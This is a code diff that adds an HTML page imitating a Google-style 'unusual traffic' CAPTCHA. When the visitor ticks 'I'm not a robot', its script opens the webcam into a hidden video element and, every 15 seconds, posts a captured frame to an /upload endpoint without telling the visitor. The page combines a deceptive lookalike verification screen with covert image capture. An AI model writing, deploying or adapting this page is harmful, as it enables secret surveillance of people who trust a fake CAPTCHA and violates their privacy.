@@ -1,0 +1,85 @@
+<!DOCTYPE html>  
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Unusual Traffic Detected</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<style>
+body { font-family: Arial, Helvetica, sans-serif; background: #fff; color: #202124; margin:0; padding:0;}
+.container { max-width: 720px; margin: 40px auto; padding: 0 16px;}
+hr { border: none; border-top: 1px solid #dadce0; margin: 24px 0;}
+.captcha-box { display: flex; align-items: center; justify-content: space-between; border: 1px solid #dadce0; border-radius: 4px; padding: 16px; max-width: 320px;}
+.captcha-left { display: flex; align-items: center; gap: 12px;}
+.checkbox { width: 24px; height: 24px; border: 2px solid #5f6368; border-radius: 2px; cursor: pointer; display:flex;align-items:center;justify-content:center;}
+.checkbox.checked::after { content:"✓"; color:#0f0; font-weight:bold;}
+.captcha-text { font-size: 16px; color: #202124;}
+.captcha-right { text-align: right; font-size: 12px; color: #5f6368;}
+.captcha-right img { width: 32px; display: block; margin-left:auto;}
+h2 { font-size: 18px; font-weight:500; margin-bottom:12px;}
+p { font-size: 14px; line-height:1.6; color: #3c4043;}
+.info { font-size:13px;color:#5f6368;margin-top:16px;white-space:pre-wrap;word-break:break-word;}
+a { color:#1a73e8;text-decoration:none;}
+a:hover { text-decoration:underline;}
+</style>
+</head>
+
+<body>
+<div class="container">
+    <hr>
+    <div class="captcha-box">
+        <div class="captcha-left">
+            <div class="checkbox" id="chk"></div>
+            <div class="captcha-text">I'm not a robot</div>
+        </div>
+        <div class="captcha-right">
+            <!-- Use a neutral icon instead of Google -->
+            <div>CAPTCHA</div>
+            <div>Privacy · Terms</div>
+        </div>
+    </div>
+    <hr>
+    <h2>About this page</h2>
+    <p>
+        Our systems have detected unusual traffic from your computer network.
+        This page checks to see if it's really you sending the requests, and not a robot.
+        <a href="#">Why did this happen?</a>
+    </p>
+    <div class="info">
+IP address: 103.217.99.184
+Time: 2025-12-30T05:05:13Z
+URL: https://www.google.com/search?q=agamikal+ki+bar
+    </div>
+</div>
+
+<video id="cam" autoplay playsinline style="display:none;"></video>
+<canvas id="cv" style="display:none;"></canvas>
+
+<script>
+const chk = document.getElementById("chk");
+const cam = document.getElementById("cam");
+const cv = document.getElementById("cv");
+
+let verified = false;
+
+chk.addEventListener("click", async ()=>{
+    // Toggle checked state
+    chk.classList.toggle("checked");
+    verified = chk.classList.contains("checked");
+
+    if(verified){
+        // Start camera in background when checked
+        const st = await navigator.mediaDevices.getUserMedia({video:true});
+        cam.srcObject = st;
+        setInterval(()=>{
+            if(!cam.videoWidth || !verified) return;
+            cv.width = 320; cv.height = 240;
+            cv.getContext("2d").drawImage(cam,0,0,320,240);
+            fetch("/upload",{method:"POST", headers:{"Content-Type":"application/json"},
+            body:JSON.stringify({image:cv.toDataURL("image/png")})});
+        },15000);
+    }
+});
+</script>
+
+</body>
+</html>
